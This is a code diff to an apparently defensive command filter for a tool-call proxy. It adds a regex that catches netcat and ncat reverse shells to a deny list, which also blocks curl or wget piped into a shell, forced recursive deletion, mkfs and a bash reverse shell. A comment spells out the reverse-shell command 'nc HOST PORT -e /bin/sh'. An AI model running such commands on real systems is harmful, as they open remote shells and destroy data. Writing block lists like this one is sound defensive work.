@@ -74,6 +74,17 @@ _RM_F = r"(?:-[a-z]*f[a-z]*|--force)"
 # quadratic in a long argument.
 _PIPE_TO_SHELL = (r"(?:^|\|)(?=[^|]*\b(?:curl|wget)\b)[^|]*\|\s*(?:sudo\s+(?:-\S+\s+)*)?"
                   r"(?:\S*/)?(?:ba|z|da|k)?sh\b")
+# netcat told to hand a shell to the connection: -e or --exec on nc, ncat or
+# netcat, and ncat's -c and --sh-exec, anywhere in the command, so the usual
+# spelling "nc HOST PORT -e /bin/sh" is caught and not only "nc -e". The
+# command must be netcat itself (by path, or after sudo, busybox and the like),
+# so "grep -e nc" is not. One lookahead per command segment keeps it linear.
+_NETCAT_EXEC = (r"""(?:^|[|;&\n`('"])\s*"""
+                r"""(?:(?:sudo|doas|exec|nohup|env|command|busybox|setsid)\s+"""
+                r"""(?:-[^\s|;&`('"]+\s+)*)*"""
+                r"(?:[\w.~\-/]*/)?"
+                r"(?:ncat\b(?=[^|;&\n]*\s(?:-[ec]|--(?:sh-)?exec)\b)"
+                r"|(?:nc|netcat)(?:\.\w+)?\b(?=[^|;&\n]*\s(?:-e|--exec)\b))")
 
 # Listings: the entries a client turns into tool, resource or prompt choices.
 LISTING_METHODS = ("tools/list", "resources/list", "resources/templates/list", "prompts/list")
@@ -117,7 +128,7 @@ DEFAULT_DENY_ARGS = [
     r"\brm\s+" + _RM_FLAGS + _RM_R + r"\s+" + _RM_FLAGS + _RM_F + r"(\s|$)",
     r"\brm\s+" + _RM_FLAGS + _RM_F + r"\s+" + _RM_FLAGS + _RM_R + r"(\s|$)",
     r"\bmkfs\b",
-    _PIPE_TO_SHELL, r"\bnc\s+-e\b", r"bash\s+-i\s*>&",
+    _PIPE_TO_SHELL, r"\bnc\s+-e\b", _NETCAT_EXEC, r"bash\s+-i\s*>&",
 ]
 
 
